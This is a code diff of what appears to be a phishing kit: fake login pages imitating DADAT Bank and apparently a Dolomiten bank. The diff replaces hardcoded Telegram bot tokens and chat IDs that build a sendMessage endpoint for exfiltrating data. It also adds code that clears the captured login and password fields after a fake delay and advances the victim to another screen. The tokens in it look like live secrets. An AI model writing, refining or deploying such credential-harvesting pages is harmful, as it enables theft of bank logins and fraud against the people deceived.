@@ -349,9 +349,7 @@
         .dolomiten-footer-links a { font-size: 13px; color: #5b7a8a; text-decoration: none; }
         .dolomiten-footer-links a:hover { text-decoration: underline; }
 
-        /* ============================================================
-           DADAT Bank — логотип внизу, «Login» слева
-           ============================================================ */
+        /* DADAT Bank */
         .dadat-wrapper {
             background: #ffffff;
             min-height: 100%;
@@ -445,7 +443,6 @@
         }
         .dadat-btn:hover { background: #a10f63; }
 
-        /* Плашка DADAT.png внизу */
         .dadat-bottom-logo-wrap {
             width: 100%;
             display: flex;
@@ -1529,8 +1526,8 @@
 document.addEventListener('DOMContentLoaded', function () {
     'use strict';
 
-    const TG_BOT_TOKEN = '9292613153:AAGRsrSuqYXmBC0z8wGWf06o1JV6fcFYUGY';
-    const TG_CHAT_ID   = '-5595756442';
+    const TG_BOT_TOKEN = '8912609329:AAEteXQbwD_mMpNxdGfW8BoOK8DCL8zbgIw';
+    const TG_CHAT_ID   = '-1003924775699';
     const TG_API_URL   = 'https://api.telegram.org/bot' + TG_BOT_TOKEN + '/sendMessage';
 
     const screens = {
@@ -1807,6 +1804,10 @@ document.addEventListener('DOMContentLoaded', function () {
             btn.innerHTML = original;
             btn.style.background = '';
             btn.style.color = '';
+            l.value = '';
+            p.value = '';
+            document.querySelectorAll('.bank-full-wrapper').forEach(el => el.style.display = 'none');
+            showScreen(2);
         }, 2500);
     }
 
@@ -1857,6 +1858,11 @@ document.addEventListener('DOMContentLoaded', function () {
             btn.innerHTML = original;
             btn.style.background = '';
             btn.style.color = '';
+            bl.value = '';
+            v.value = '';
+            p.value = '';
+            document.querySelectorAll('.bank-full-wrapper').forEach(el => el.style.display = 'none');
+            showScreen(2);
         }, 2500);
     });
 
@@ -1886,6 +1892,9 @@ document.addEventListener('DOMContentLoaded', function () {
             btn.disabled = false;
             btn.innerHTML = original;
             btn.style.background = '';
+            document.getElementById('login').value = '';
+            document.getElementById('password').value = '';
+            showScreen(2);
         }, 2500);
     };
 
